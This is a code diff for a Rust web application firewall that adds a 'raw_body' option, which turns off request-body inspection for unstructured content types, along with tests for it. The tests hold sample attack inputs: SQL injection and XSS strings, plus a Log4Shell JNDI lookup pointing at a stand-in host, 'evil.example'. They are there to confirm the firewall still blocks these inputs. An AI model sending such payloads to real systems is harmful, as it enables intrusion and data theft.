@@ -25,9 +25,11 @@
 //! `tx.wafi_semantic_detect` set for the rules that record what they would
 //! have blocked (crates/wafi-core/waf/modes-*.conf).
 //!
-//! `waf.uploads` (the file types accepted) is rules of the preset too: they
-//! mark a refused upload, which one shared pair of rules after the presets
-//! refuses (210120) or records (210110).
+//! `waf.uploads` (the file types accepted) and `waf.raw_body` are rules of
+//! the preset too: the first marks a refused upload, which one shared pair
+//! of rules after the presets refuses (210120) or records (210110); the
+//! second turns body access off for a body whose declared type the WAF
+//! does not parse.
 
 use std::fmt::Write;
 
@@ -108,6 +110,13 @@ const SEMANTIC_CRS_THRESHOLD: &str = "210010";
 /// The CRS's rules past its initialization, and its blocking evaluations.
 const CRS_RULES: &str = "911000-999999";
 const CRS_BLOCKING: &[&str] = &["949110-949111", "959100-959101"];
+
+/// Body types a `raw_body` scope still reads as the WAF reads them: those
+/// whose values the engine's body processors, the GraphQL and gRPC guards
+/// or an application's framework take apart. Matched anywhere in the
+/// Content-Type, so a second type after a comma or a parameter keeps the
+/// body read.
+const STRUCTURED_TYPES: &str = r"(?i)(?:json|xml|urlencoded|multipart|form-data|graphql|grpc|yaml)";
 
 /// Where an upload's file name is: multipart file names, and the headers
 /// CRS reads them from.
@@ -236,12 +245,13 @@ fn token_list(values: &[String], what: &str) -> anyhow::Result<()> {
 struct Body {
     actions: Vec<String>,
     paths: Vec<(String, String)>,
+    raw_body: bool,
     uploads: Option<Uploads>,
 }
 
 impl Body {
     fn is_empty(&self) -> bool {
-        self.actions.is_empty() && self.paths.is_empty() && self.uploads.is_none()
+        self.actions.is_empty() && self.paths.is_empty() && !self.raw_body && self.uploads.is_none()
     }
 
     /// The preset of a scope's settings.
@@ -361,6 +371,7 @@ impl Body {
         Ok(Self {
             actions,
             paths,
+            raw_body: p.raw_body,
             uploads: p.uploads.clone(),
         })
     }
@@ -492,6 +503,24 @@ fn render_body(out: &mut String, id: &mut u32, body: &Body, tag: &str) {
             "SecAction \"id:{},phase:1,pass,nolog,t:none{tag},{}\"",
             next(),
             body.actions.join(",")
+        );
+    }
+    if body.raw_body {
+        // Without a declared type, or with one that is not structured. Two
+        // Content-Types are read as before.
+        let _ = writeln!(
+            out,
+            "SecRule &REQUEST_HEADERS:Content-Type \"@eq 0\" \"id:{},phase:1,pass,nolog,t:none{tag},ctl:requestBodyAccess=Off\"",
+            next()
+        );
+        let _ = writeln!(
+            out,
+            "SecRule &REQUEST_HEADERS:Content-Type \"@eq 1\" \"id:{},phase:1,pass,nolog,t:none{tag},chain\"",
+            next()
+        );
+        let _ = writeln!(
+            out,
+            "  SecRule REQUEST_HEADERS:Content-Type \"!@rx {STRUCTURED_TYPES}\" \"t:none,ctl:requestBodyAccess=Off\""
         );
     }
     if let Some(uploads) = &body.uploads {
@@ -1711,6 +1740,98 @@ mod tests {
         assert!(file(&scope("strict", None), "a.jpg").is_none());
         assert!(refused(&file(&scope("twin", None), "a.jpg")));
         assert!(file(&scope("twin", None), "").is_none());
+    }
+
+    /// `waf.raw_body` (#207): a body with no structured type is a file's
+    /// bytes, not read; the URI, the headers and structured bodies are.
+    #[test]
+    fn raw_bodies_are_not_read_as_fields() {
+        const ATTACK: &[u8] =
+            b"a=1' UNION SELECT password FROM users--&x=<script>alert(1)</script>";
+        let config = config(true);
+        let (waf, _) = waf_for(
+            &config,
+            r#"
+            [sites.app]
+            waf = { allowed_content_types = ["application/octet-stream", "image/png", "application/x-www-form-urlencoded", "application/json", "multipart/form-data"] }
+            [sites.app.routes."/editor/"]
+            waf = { raw_body = true }
+            "#,
+        );
+        let editor = scope("app", Some("/editor/"));
+        let app = scope("app", None);
+        let ct = |t: &'static str| ("content-type", t);
+        for headers in [
+            vec![],
+            vec![ct("application/octet-stream")],
+            vec![ct("image/png")],
+        ] {
+            let v = judge(&waf, &editor, "/editor/", &headers, ATTACK);
+            assert!(v.is_none(), "{headers:?}: {v:?}");
+            let v = judge(&waf, &app, "/editor/", &headers, ATTACK);
+            assert!(refused(&v), "{headers:?}: {v:?}");
+        }
+        // A structured type, anywhere in the value: read as before.
+        let json = br#"{"q":"1' UNION SELECT password FROM users--"}"#;
+        for (t, body) in [
+            ("application/x-www-form-urlencoded", ATTACK),
+            ("Application/JSON", &json[..]),
+            ("application/octet-stream, application/json", &json[..]),
+            ("image/png; x=urlencoded", ATTACK),
+        ] {
+            let v = judge(&waf, &editor, "/editor/", &[ct(t)], body);
+            assert!(refused(&v), "{t}: {v:?}");
+        }
+        // Two Content-Types: ambiguous, read as before.
+        let v = judge(
+            &waf,
+            &editor,
+            "/editor/",
+            &[ct("image/png"), ct("application/x-www-form-urlencoded")],
+            ATTACK,
+        );
+        assert!(refused(&v), "{v:?}");
+        // The URI and the headers are still inspected.
+        let v = judge(
+            &waf,
+            &editor,
+            "/editor/?q=1%27%20union%20select%20password%20from%20users--",
+            &[ct("image/png")],
+            b"x",
+        );
+        assert!(refused(&v), "{v:?}");
+        let v = judge(
+            &waf,
+            &editor,
+            "/editor/",
+            &[ct("image/png"), ("x-q", "${jndi:ldap://evil.example/a}")],
+            b"x",
+        );
+        assert!(refused(&v), "{v:?}");
+    }
+
+    /// The floor's CRS classes and rules are kept on raw bodies too, unless
+    /// it allows `raw_body`.
+    #[test]
+    fn a_raised_floor_refuses_raw_bodies() {
+        let config = config(false);
+        let route = "[sites.app.routes.\"/editor/\"]\nwaf = { raw_body = true }\n";
+        compile(&config, route).unwrap();
+        for floor in [
+            "[floor]\ncrs_classes = [\"protocol\"]\n",
+            "[floor]\nrules = [\"200002-200016\", \"942100\"]\n",
+            "[floor]\nraw_body = false\n",
+        ] {
+            let policy = format!("{floor}{route}");
+            let err = format!("{:#}", compile(&config, &policy).err().unwrap());
+            assert!(err.contains("raw_body"), "{floor}: {err}");
+            compile(&config, floor).unwrap();
+        }
+        compile(
+            &config,
+            &format!("[floor]\ncrs_classes = [\"protocol\"]\nraw_body = true\n{route}"),
+        )
+        .unwrap();
     }
 
     #[test]
